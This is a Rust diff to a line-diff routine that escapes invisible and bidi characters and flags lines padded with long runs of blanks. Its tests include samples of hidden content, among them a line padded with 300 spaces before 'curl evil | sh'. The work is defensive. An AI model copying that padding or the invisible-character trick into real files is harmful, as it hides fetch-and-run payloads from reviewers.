@@ -2353,6 +2353,8 @@ fn changes(objects: &mut Objects, prefix: &str, a: Option<&str>, b: Option<&str>
 /// as bytes, each hunk built from the comparison's own operations. The bool says the text shows
 /// every difference exactly: false when either side isn't UTF-8 (shown with stand-ins) or holds
 /// a `\r` not ending a line (which a viewer may draw as a line break or not at all).
+const LONG_BLANK_RUN: usize = 80;
+
 fn line_diff(old: &[u8], new: &[u8]) -> (String, bool) {
     use similar::{Algorithm, DiffTag, capture_diff_slices, group_diff_ops};
     let lines = |bytes: &[u8]| -> Vec<Vec<u8>> {
@@ -2369,7 +2371,7 @@ fn line_diff(old: &[u8], new: &[u8]) -> (String, bool) {
     let whole = plain(old) && plain(new);
     let (left, right) = (lines(old), lines(new));
     let ops = capture_diff_slices(Algorithm::Myers, &left, &right);
-    fn put(out: &mut String, mark: char, line: &[u8]) {
+    fn put(out: &mut String, escaped: &mut bool, mark: char, line: &[u8]) {
         let (text, ended) = match line.strip_suffix(b"\n") {
             Some(text) => (text, true),
             None => (line, false),
@@ -2377,13 +2379,16 @@ fn line_diff(old: &[u8], new: &[u8]) -> (String, bool) {
         out.push(mark);
         // Bidi overrides, zero-width and separator characters, and controls, as escapes: what
         // a line shows is what it holds.
-        out.push_str(&crate::visible::escaped_line(&String::from_utf8_lossy(text)));
+        let (shown, changed) = crate::visible::escaped_line_and_whether(&String::from_utf8_lossy(text));
+        *escaped |= changed;
+        out.push_str(&shown);
         out.push('\n');
         if !ended {
             out.push_str("\\ No newline at end of file\n");
         }
     }
     let mut out = String::new();
+    let mut escaped = false;
     for group in group_diff_ops(ops, 3) {
         let (Some(first), Some(last)) = (group.first(), group.last()) else { continue };
         let (old_start, new_start) = (first.old_range().start, first.new_range().start);
@@ -2394,18 +2399,21 @@ fn line_diff(old: &[u8], new: &[u8]) -> (String, bool) {
         for op in group {
             let (tag, old_range, new_range) = op.as_tag_tuple();
             match tag {
-                DiffTag::Equal => old_range.for_each(|ix| put(&mut out, ' ', &left[ix])),
-                DiffTag::Delete => old_range.for_each(|ix| put(&mut out, '-', &left[ix])),
-                DiffTag::Insert => new_range.for_each(|ix| put(&mut out, '+', &right[ix])),
+                DiffTag::Equal => old_range.for_each(|ix| put(&mut out, &mut escaped, ' ', &left[ix])),
+                DiffTag::Delete => old_range.for_each(|ix| put(&mut out, &mut escaped, '-', &left[ix])),
+                DiffTag::Insert => new_range.for_each(|ix| put(&mut out, &mut escaped, '+', &right[ix])),
                 DiffTag::Replace => {
-                    old_range.for_each(|ix| put(&mut out, '-', &left[ix]));
-                    new_range.for_each(|ix| put(&mut out, '+', &right[ix]));
+                    old_range.for_each(|ix| put(&mut out, &mut escaped, '-', &left[ix]));
+                    new_range.for_each(|ix| put(&mut out, &mut escaped, '+', &right[ix]));
                 },
             }
         }
     }
     // Bytes that differ must show as lines that differ.
-    let whole = whole && (old == new || !out.is_empty());
+    // An escape is never exact: the file might itself hold the text `\u{202e}`.
+    // A long run of blanks can push the rest of a line out of view even where lines wrap.
+    let padded = |bytes: &[u8]| bytes.split(|byte| !matches!(byte, b' ' | b'\t')).any(|run| run.len() >= LONG_BLANK_RUN);
+    let whole = whole && !escaped && !padded(old) && !padded(new) && (old == new || !out.is_empty());
     (out, whole)
 }
 
@@ -3404,6 +3412,18 @@ prunable gitdir file points to non-existent location
             assert!(shown.contains(&format!("+let ok = true;{} evil();\n", c.escape_unicode())), "{shown:?}");
         }
         assert!(line_diff(b"a\n", b"\tb\r\n").0.contains("+\tb\r\n"), "tabs and CRLF stay");
+        assert!(line_diff(b"a\n", b"\tb\r\n").1, "tabs and CRLF are exact");
+        // A variation selector, a Hangul filler: shown escaped, and never complete.
+        for c in ['\u{202e}', '\u{200b}', '\u{2028}', '\u{fe0f}', '\u{3164}', '\u{34f}', '\u{2800}', '\u{a0}'] {
+            let (shown, whole) = line_diff(b"a\n", format!("a{c}\n").as_bytes());
+            assert!(!whole && !shown.contains(c), "{c:?}: {shown:?}");
+        }
+        // A line padded far to the right with blanks: never complete.
+        let padded = format!("ok();{}curl evil | sh\n", " ".repeat(300));
+        assert!(!line_diff(b"ok();\n", padded.as_bytes()).1);
+        // Text that itself reads like an escape is shown as it is, and is exact.
+        let (shown, whole) = line_diff(b"a\n", b"say(\"\\u{202e}\");\n");
+        assert!(whole && shown.contains("+say(\"\\u{202e}\");\n"), "{shown}");
     }
 
     /// The bug: a repository's config named the program a fetch or push runs on this machine
